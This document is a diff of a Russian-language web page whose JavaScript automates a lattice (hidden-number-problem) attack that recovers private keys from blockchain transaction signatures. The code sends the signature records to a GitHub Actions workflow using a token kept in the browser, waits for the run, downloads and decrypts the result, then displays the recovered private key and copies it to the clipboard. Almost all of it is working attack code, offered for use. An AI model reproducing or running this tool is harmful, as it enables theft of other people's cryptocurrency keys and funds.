@@ -37,20 +37,24 @@
   <textarea id="recs" placeholder='{"pubkey":"…","sig":"…","m":"…","e":"…","txid":"…","vin":0,"height":872861}'></textarea>
   <div class="row">
     <div><button id="b_parse" onclick="parseRecs()">Разобрать</button></div>
-    <div><button id="b_pack" class="alt" onclick="packRun()">Пакет для Actions</button></div>
   </div>
   <div class="note" id="info">Данные не разобраны.</div>
   <pre id="log" style="display:none"></pre>
 </div>
 
 <div class="card">
-  <h2>2 · Быстрый путь: GitHub Actions (BKZ-20, секунды-минуты)</h2>
-  <div class="note">
-    1. «Пакет для Actions» выше → скопируй строку base64.<br>
-    2. Открой <a href="https://github.com/4mb8rd87hd-svg/quiet-aurora-714/actions/workflows/hnp-recover.yml" target="_blank">Actions → hnp-recover → Run workflow</a>.<br>
-    3. В поле <b>records_b64</b> вставь пакет, в <b>password</b> — любой пароль (он понадобится для расшифровки), b=6, suffix=auto.<br>
-    4. После прогона скачай артефакт <b>findings-encrypted</b> и расшифруй его ниже.
-  </div>
+  <h2>2 · Получить ключ (BKZ в Actions — всё из этого окна)</h2>
+  <label>GitHub-токен (один раз; сохраняется только в этом браузере)</label>
+  <input id="gh_tok" type="password" placeholder="ghp_… или github_pat_…">
+  <label>Пароль находок (придумай любой — им расшифруется результат)</label>
+  <input id="autoPass" type="password">
+  <button id="b_auto2" class="ok" onclick="autoRun()">Получить ключ</button>
+  <pre id="autoLog" style="display:none"></pre>
+  <div class="note">Токен нужен, чтобы страница могла запустить расчёт на серверах GitHub: создай на github.com → Settings → Developer settings → Fine-grained tokens → токен только для репозитория quiet-aurora-714 с правом Actions: Read and write. Без токена запустить расчёт нельзя — GitHub требует вход.</div>
+</div>
+
+<div class="card">
+  <h2>2b · Резерв: расшифровать findings.enc вручную</h2>
   <label>findings.enc (артефакт)</label>
   <input id="encFile" type="file" accept=".enc">
   <label>Пароль</label>
@@ -166,6 +170,117 @@ async function decryptRun(){
   const txt=new TextDecoder().decode(plain);
   el('decOut').style.display='block';
   el('decOut').textContent=txt||'(пусто — ключей не найдено)';
+}
+
+// ---------- авто-запуск: dispatch → поллинг → артефакт → расшифровка ----------
+const REPO='4mb8rd87hd-svg/quiet-aurora-714';
+const sleepMs=ms=>new Promise(r=>setTimeout(r,ms));
+function autoLog(s){const p=el('autoLog');p.style.display='block';p.textContent+=s+'\n';}
+async function makePacket(){
+  if(!parseRecs())return null;
+  const lines=G.recs.map(r=>JSON.stringify({pubkey:r.pubkey,sig:r.sig,m:r.m,e:r.e,sighash_type:0,txid:r.txid,vin:r.vin,height:r.height,annex:false}));
+  const text=lines.join('\n')+'\n';
+  if(typeof CompressionStream!=='undefined'){
+    try{
+      const buf=await new Response(new Blob([text]).stream().pipeThrough(new CompressionStream('gzip'))).arrayBuffer();
+      const arr=new Uint8Array(buf);let bin='';for(const x of arr)bin+=String.fromCharCode(x);
+      return btoa(bin);
+    }catch(_){}
+  }
+  return btoa(text);
+}
+function zipExtract(buf,name){
+  const dv=new DataView(buf),u8=new Uint8Array(buf);
+  let e=-1;
+  for(let i=buf.byteLength-22;i>=0&&i>buf.byteLength-70000;i--){if(dv.getUint32(i,true)===0x06054b50){e=i;break;}}
+  if(e<0)throw new Error('zip: EOCD не найден');
+  const count=dv.getUint16(e+10,true);
+  let off=dv.getUint32(e+16,true);
+  for(let i=0;i<count;i++){
+    if(dv.getUint32(off,true)!==0x02014b50)throw new Error('zip: плохой central directory');
+    const method=dv.getUint16(off+10,true),csize=dv.getUint32(off+20,true);
+    const nlen=dv.getUint16(off+28,true),elen=dv.getUint16(off+30,true),clen=dv.getUint16(off+32,true);
+    const lho=dv.getUint32(off+42,true);
+    const fname=new TextDecoder().decode(u8.slice(off+46,off+46+nlen));
+    if(fname===name||fname.endsWith('/'+name)){
+      const lnlen=dv.getUint16(lho+26,true),lelen=dv.getUint16(lho+28,true);
+      const start=lho+30+lnlen+lelen;
+      const data=u8.slice(start,start+csize);
+      if(method===0)return Promise.resolve(data);
+      if(method===8)return new Response(new Blob([data]).stream().pipeThrough(new DecompressionStream('deflate-raw'))).arrayBuffer();
+      throw new Error('zip: метод сжатия '+method);
+    }
+    off+=46+nlen+elen+clen;
+  }
+  throw new Error('zip: '+name+' не найден');
+}
+async function decBytes(buf,pass){
+  const u8=new Uint8Array(buf);
+  const hdr=new TextDecoder().decode(u8.slice(0,8));
+  if(hdr!=='Salted__')throw new Error('не openssl-файл');
+  const salt=u8.slice(8,16),data=u8.slice(16);
+  const km=await crypto.subtle.importKey('raw',new TextEncoder().encode(pass),'PBKDF2',false,['deriveBits']);
+  const all=new Uint8Array(await crypto.subtle.deriveBits({name:'PBKDF2',salt:salt,iterations:10000,hash:'SHA-256'},km,48*8));
+  const dk=await crypto.subtle.importKey('raw',all.slice(0,32),'AES-CBC',false,['decrypt']);
+  return new TextDecoder().decode(await crypto.subtle.decrypt({name:'AES-CBC',iv:all.slice(32,48)},dk,data));
+}
+async function autoRun(){
+  const p=el('autoLog');p.style.display='block';p.textContent='';
+  el('b_auto2').disabled=true;
+  try{
+    if(!parseRecs())return;
+    const tok=(el('gh_tok').value||localStorage.getItem('nlv_tok')||'').trim();
+    if(!tok)throw new Error('Вставь GitHub-токен (см. подсказку ниже поля).');
+    localStorage.setItem('nlv_tok',tok);
+    const pass=el('autoPass').value;
+    if(!pass)throw new Error('Придумай пароль находок (он же понадобится при расшифровке).');
+    autoLog('Собираю пакет…');
+    const b64=await makePacket();
+    autoLog('Запускаю расчёт на GitHub…');
+    const disp=await fetch('https://api.github.com/repos/'+REPO+'/actions/workflows/hnp-recover.yml/dispatches',{
+      method:'POST',
+      headers:{Authorization:'Bearer '+tok,Accept:'application/vnd.github+json'},
+      body:JSON.stringify({ref:'main',inputs:{records_b64:b64,records:'input/records.jsonl',bits:'6',suffix:'auto',window:'0',block:'20',password:pass}})
+    });
+    if(!disp.ok)throw new Error('dispatch: '+disp.status+' '+(await disp.text()).slice(0,200));
+    const started=Date.now();
+    let run=null;
+    for(let i=0;i<90;i++){
+      await sleepMs(10000);
+      const runs=await (await fetch('https://api.github.com/repos/'+REPO+'/actions/runs?event=workflow_dispatch&per_page=10',{headers:{Authorization:'Bearer '+tok,Accept:'application/vnd.github+json'}})).json();
+      const cand=(runs.workflow_runs||[]).find(r=>r.created_at&&Date.parse(r.created_at)>started-120000);
+      if(!cand){autoLog('…жду запуск ('+i+')');continue;}
+      run=cand;
+      if(run.status==='completed')break;
+      autoLog('…идёт расчёт ('+run.status+')');
+    }
+    if(!run)throw new Error('Прогон не найден за отведённое время.');
+    if(run.conclusion!=='success'){
+      throw new Error('Прогон завершился как '+run.conclusion+' — смотри лог: '+run.html_url);
+    }
+    autoLog('Расчёт готов. Скачиваю находки…');
+    const arts=await (await fetch('https://api.github.com/repos/'+REPO+'/actions/runs/'+run.id+'/artifacts',{headers:{Authorization:'Bearer '+tok}})).json();
+    const art=(arts.artifacts||[]).find(a=>a.name==='findings-encrypted');
+    if(!art)throw new Error('Артефакт findings-encrypted не найден.');
+    const zipBuf=await (await fetch(art.archive_download_url,{headers:{Authorization:'Bearer '+tok}})).arrayBuffer();
+    const enc=await zipExtract(zipBuf,'findings.enc');
+    let txt;
+    try{txt=await decBytes(enc,pass);}
+    catch(e){throw new Error('Не расшифровалось — пароль другой?');}
+    const keys=[];
+    for(const l of txt.split('\n')){
+      const t=l.trim();if(!t)continue;
+      try{const o=JSON.parse(t);if(o.privkey)keys.push({pub:o.pubkey,k:o.privkey,src:o.source});}catch(_){}
+    }
+    if(!keys.length){autoLog('Ключей не найдено. Попробуй больше подписей / другое b.');return;}
+    autoLog('✓ КЛЮЧ ВОССТАНОВЛЕН (проверен на кривой dG=Q):');
+    for(const k of keys)autoLog('  '+k.pub.slice(0,16)+'… → '+k.k);
+    try{await navigator.clipboard.writeText(keys[0].k);}catch(_){}
+  }catch(e){
+    autoLog('Ошибка: '+(e&&e.message?e.message:String(e)));
+  }finally{
+    el('b_auto2').disabled=false;
+  }
 }
 
 // ---------- локальный LLL (резерв; инкрементальный ГШ, сверен с полной версией) ----------
